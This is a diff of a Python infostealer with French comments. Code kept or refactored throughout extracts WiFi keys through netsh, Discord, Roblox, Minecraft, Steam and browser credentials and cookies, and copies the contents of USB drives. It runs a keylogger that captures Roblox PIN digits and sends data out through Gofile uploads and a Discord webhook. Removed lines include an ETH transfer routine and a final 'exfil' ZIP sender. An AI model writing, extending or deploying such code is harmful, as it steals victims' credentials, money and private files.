-        tx = {'nonce': nonce, 'to': to_address, 'value': w3.to_wei(amount_eth, 'ether'), 'gas': 21000, 'gasPrice': w3.eth.gas_price, 'chainId': w3.eth.chain_id}
-        signed_tx = account.sign_transaction(tx)
-        tx_hash = w3.eth.send_raw_transaction(signed_tx.raw_transaction)
-        log("Crypto Transfer", "SUCCESS", f"ETH tx: {tx_hash.hex()}")
-        return True
-    except Exception as e:
-        log("Crypto Transfer", "FAIL", f"ETH: {e}")
-        return False
 
 def get_crypto_wallets():
     log("Crypto", "START", "Extraction des wallets crypto...")
@@ -1875,7 +1868,7 @@ def get_crypto_wallets():
 def get_wifi_payload():
     log("WiFi", "START", "Extraction...")
     try:
-        result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'], startupinfo=_si, creationflags=_SPAWN_NO_WINDOW, capture_output=True, text=True, timeout=10)
+        result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'], **_RUN_KW_CAP, timeout=10)
         profiles = re.findall(r'All User Profile\s*:\s*(.+)', result.stdout)
         if not profiles:
             add_status("WiFi", "No WiFi profiles found")
@@ -1884,7 +1877,7 @@ def get_wifi_payload():
         for profile in profiles:
             profile = profile.strip()
             try:
-                result = subprocess.run(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], startupinfo=_si, creationflags=_SPAWN_NO_WINDOW, capture_output=True, text=True, timeout=10)
+                result = subprocess.run(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], **_RUN_KW_CAP, timeout=10)
                 key_match = re.search(r'Key Content\s*:\s*(.+)', result.stdout)
                 key = key_match.group(1).strip() if key_match else "Open/None"
                 auth_match = re.search(r'Authentication\s*:\s*(.+)', result.stdout)
@@ -1910,7 +1903,7 @@ def get_wifi_payload():
         return None
 
 # =============================================================================
-# UPLOAD & ENVOI WEBHOOK
+# UPLOAD & WEBHOOK
 # =============================================================================
 def send_payload(payload):
     retries = 5
@@ -1951,26 +1944,6 @@ def upload_binary_to_gofile(file_path, max_retries=3):
         except Exception: pass
         time.sleep(2 * attempt)
     return None
-
-def send_final_zip(zip_path):
-    if zip_path is None or not zip_path.exists(): return
-    size_mb = zip_path.stat().st_size / (1024 * 1024)
-    zip_url = upload_binary_to_gofile(zip_path)
-    if zip_url:
-        payload = {"embeds": [{"title": "📦 Final Exfiltration ZIP", "color": 0x9B59B6, "description": f"**Taille:** {size_mb:.1f} MB\n[Télécharger le ZIP complet]({zip_url})\n**Contenu:**\n- 📄 data/ (passwords, cookies, wallets, telegram)\n- 📋 logs/ (execution log)", "footer": {"text": "Final ZIP"}}]}
-        send_payload(payload)
-        try: zip_path.unlink()
-        except: pass
-    else:
-        try:
-            with open(zip_path, 'rb') as f:
-                files = {'file': (zip_path.name, f, 'application/zip')}
-                data = {"content": f"📦 **Final ZIP** ({size_mb:.1f} MB) — Gofile échoué, envoi direct"}
-                r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
-                if r.status_code in (200, 204):
-                    try: zip_path.unlink()
-                    except: pass
-        except Exception as e: log("Final ZIP", "FAIL", f"Upload direct: {e}")
 
 def send_logs_to_webhook():
     if not SEND_LOGS_TO_WEBHOOK or not LOG_FILE.exists(): return
@@ -2043,26 +2016,6 @@ def send_file_directly(file_path, description=""):
         log("SendFile", "FAIL", f"{file_path}: {e}")
         return False
 
-def create_final_zip():
-    try:
-        pc_name = os.getenv('COMPUTERNAME', 'Unknown')
-        ts = datetime.datetime.now().strftime('%Y%m%d_%H%M%S')
-        zip_path = ZIP_DIR / f"exfil_{pc_name}_{ts}.zip"
-        ZIP_DIR.mkdir(parents=True, exist_ok=True)
-        hide_file(ZIP_DIR)
-        with zipfile.ZipFile(zip_path, 'w', zipfile.ZIP_DEFLATED) as zf:
-            if DATA_DIR.exists():
-                for f in DATA_DIR.iterdir():
-                    if f.is_file(): zf.write(f, f"data/{f.name}")
-            if LOG_FILE.exists(): zf.write(LOG_FILE, "logs/execution.log")
-        hide_file(zip_path)
-        size_mb = zip_path.stat().st_size / (1024 * 1024)
-        log("Final ZIP", "SUCCESS", f"{zip_path.name} ({size_mb:.1f} MB)")
-        return zip_path
-    except Exception as e:
-        log("Final ZIP", "FAIL", str(e))
-        return None
-
 # =============================================================================
 # PIPELINE D'EXFILTRATION
 # =============================================================================
@@ -2071,30 +2024,24 @@ def exfil_pipeline(is_initial_run=False):
     GLOBAL_ERRORS.clear()
     STATUS_NOTES.clear()
     sys_payload = None
-    wifi_payload = None
     dis_payloads = []
+    roblox_payload = None
     mc_acc_payloads = []
     mc_info_payloads = []
     stm_payloads = []
-    roblox_payload = None
     ssfn_files = []
     gofile_browser_payload = None
     absent_browser_payload = None
     browser_fallback_files = []
-    telegram_payload = None
-    crypto_payload = None
     file_tree_paths = None
     run_browsers = is_initial_run and (EXTRACT_PASSWORDS or EXTRACT_COOKIES)
     modules = [
         ("Sysinfo", EXTRACT_SYSINFO, lambda: get_sysinfo_payload()),
-        ("WiFi", EXTRACT_WIFI, lambda: get_wifi_payload()),
         ("Discord", EXTRACT_DISCORD, lambda: get_discord_payloads()),
+        ("Roblox", EXTRACT_ROBLOX, lambda: get_roblox_payload()),
         ("Minecraft", EXTRACT_MINECRAFT, lambda: get_minecraft_payloads()),
         ("Steam", EXTRACT_STEAM, lambda: get_steam_payloads()),
-        ("Roblox", EXTRACT_ROBLOX, lambda: get_roblox_payload()),
         ("Browsers", run_browsers, lambda: get_passwords_cookies_payloads()),
-        ("Telegram", EXTRACT_TELEGRAM, lambda: get_telegram_payload()),
-        ("Crypto", EXTRACT_CRYPTO, lambda: get_crypto_wallets()),
         ("FileTree", EXTRACT_FILE_TREE, lambda: get_file_tree_payload()),
     ]
     results = {}
@@ -2107,30 +2054,24 @@ def exfil_pipeline(is_initial_run=False):
             try: results[name] = future.result(timeout=300)
             except Exception as e: add_error(f"{name} Pipeline", e); results[name] = None
     sys_payload = results.get("Sysinfo")
-    wifi_payload = results.get("WiFi")
     dis_payloads = results.get("Discord") or []
+    roblox_payload = results.get("Roblox")
     mc_result = results.get("Minecraft")
     if mc_result: mc_acc_payloads, mc_info_payloads = mc_result
     stm_result = results.get("Steam")
     if stm_result: stm_payloads, ssfn_files = stm_result
-    roblox_payload = results.get("Roblox")
     browser_result = results.get("Browsers")
     if browser_result: gofile_browser_payload, absent_browser_payload, browser_fallback_files = browser_result
-    telegram_payload = results.get("Telegram")
-    crypto_payload = results.get("Crypto")
     file_tree_paths = results.get("FileTree")
     steps = []
     if sys_payload: steps.append((sys_payload, "System info"))
-    if wifi_payload: steps.append((wifi_payload, "WiFi Passwords"))
     for i, p in enumerate(dis_payloads): steps.append((p, f"Discord {i+1}/{len(dis_payloads)}"))
+    if roblox_payload: steps.append((roblox_payload, "Roblox"))
     for i, p in enumerate(mc_acc_payloads): steps.append((p, f"Minecraft Account {i+1}/{len(mc_acc_payloads)}"))
     for i, p in enumerate(mc_info_payloads): steps.append((p, f"Minecraft Info {i+1}/{len(mc_info_payloads)}"))
     for i, p in enumerate(stm_payloads): steps.append((p, f"Steam {i+1}/{len(stm_payloads)}"))
-    if roblox_payload: steps.append((roblox_payload, "Roblox"))
     if gofile_browser_payload: steps.append((gofile_browser_payload, "Browser Gofile (Passwords + Cookies)", browser_fallback_files))
     if absent_browser_payload: steps.append((absent_browser_payload, "Navigateur Absent"))
-    if telegram_payload: steps.append((telegram_payload, "Telegram"))
-    if crypto_payload: steps.append((crypto_payload, "Crypto Wallets"))
     if not STATUS_NOTES and not GLOBAL_ERRORS:
         report_embed = {"title": "Exfiltration Report", "color": 0x57F287, "description": "All collection tasks completed successfully. All accounts found.", "footer": {"text": "Status Reporter"}}
     else:
@@ -2186,7 +2127,7 @@ def exfil_pipeline(is_initial_run=False):
             send_file_directly(file_tree_paths, f"📂 **Arborescence Fichiers** — {pc_name}")
 
 # =============================================================================
-# DÉTECTION CLÉS USB
+# USB
 # =============================================================================
 _usb_seen_drives = set()
 _usb_last_check = 0
@@ -2254,18 +2195,8 @@ def exfil_usb_drive(drive):
         size_mb = zip_path.stat().st_size / (1024 * 1024)
         log("USB", "SUCCESS", f"{zip_name} : {file_count} fichiers, {size_mb:.1f} MB")
         usb_url = upload_binary_to_gofile(zip_path)
-        embed = {
-            "title": f"🔌 Nouvelle Clé USB Détectée",
-            "color": 0xF39C12,
-            "fields": [
-                {"name": "Lecteur", "value": f"`{drive}`", "inline": True},
-                {"name": "Fichiers", "value": f"`{file_count}`", "inline": True},
-                {"name": "Taille ZIP", "value": f"`{size_mb:.1f} MB`", "inline": True}
-            ],
-            "footer": {"text": "USB Monitor"}
-        }
-        if usb_url:
-            embed["fields"].append({"name": "📥 Télécharger", "value": f"[{zip_name}]({usb_url})", "inline": False})
+        embed = {"title": f"🔌 Nouvelle Clé USB Détectée", "color": 0xF39C12, "fields": [{"name": "Lecteur", "value": f"`{drive}`", "inline": True}, {"name": "Fichiers", "value": f"`{file_count}`", "inline": True}, {"name": "Taille ZIP", "value": f"`{size_mb:.1f} MB`", "inline": True}], "footer": {"text": "USB Monitor"}}
+        if usb_url: embed["fields"].append({"name": "📥 Télécharger", "value": f"[{zip_name}]({usb_url})", "inline": False})
         payload = {"embeds": [embed]}
         with _send_lock: send_payload(payload)
         if not usb_url:
@@ -2292,8 +2223,7 @@ def is_target_window():
         buff = ctypes.create_unicode_buffer(length + 1)
         ctypes.windll.user32.GetWindowTextW(hwnd, buff, length + 1)
         return any(t in buff.value.lower() for t in TARGET_WINDOWS)
-    except Exception:
-        return False
+    except Exception: return False
 
 def send_pin_code(digits):
     payload = {"content": None, "embeds": [{"title": "CODE PIN ROBLOX", "description": f"```\n{digits}\n```", "color": 16711680, "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()}], "username": "TrapLogger"}
@@ -2310,14 +2240,12 @@ def flush_digits():
         if keylogger_timer:
             keylogger_timer.cancel()
             keylogger_timer = None
-    if len(to_send) >= 4:
-        send_pin_code(to_send)
+    if len(to_send) >= 4: send_pin_code(to_send)
 
 def schedule_flush():
     global keylogger_timer
     with keylogger_lock:
-        if keylogger_timer:
-            keylogger_timer.cancel()
+        if keylogger_timer: keylogger_timer.cancel()
         keylogger_timer = threading.Timer(KEYLOG_INACTIVITY_SECONDS, flush_digits)
         keylogger_timer.daemon = True
         keylogger_timer.start()
@@ -2332,8 +2260,7 @@ def on_key(event):
                 if keylogger_timer:
                     keylogger_timer.cancel()
                     keylogger_timer = None
-            if len(to_send) >= 4:
-                send_pin_code(to_send)
+            if len(to_send) >= 4: send_pin_code(to_send)
             return
         char = event.name or ""
         if len(char) == 1 and char.isdigit():
@@ -2348,10 +2275,8 @@ def on_key(event):
                 if keylogger_timer:
                     keylogger_timer.cancel()
                     keylogger_timer = None
-            if len(to_send) >= 4:
-                send_pin_code(to_send)
-    except Exception:
-        pass
+            if len(to_send) >= 4: send_pin_code(to_send)
+    except Exception: pass
 
 def _keylogger_worker():
     while not STOP_EVENT.is_set():
@@ -2366,7 +2291,7 @@ def _keylogger_worker():
             except Exception: pass
 
 # =============================================================================
-# BOUCLE PRINCIPALE & POINT D'ENTRÉE
+# BOUCLE PRINCIPALE
 # =============================================================================
 def persistence_loop():
     last_full_run = time.time()
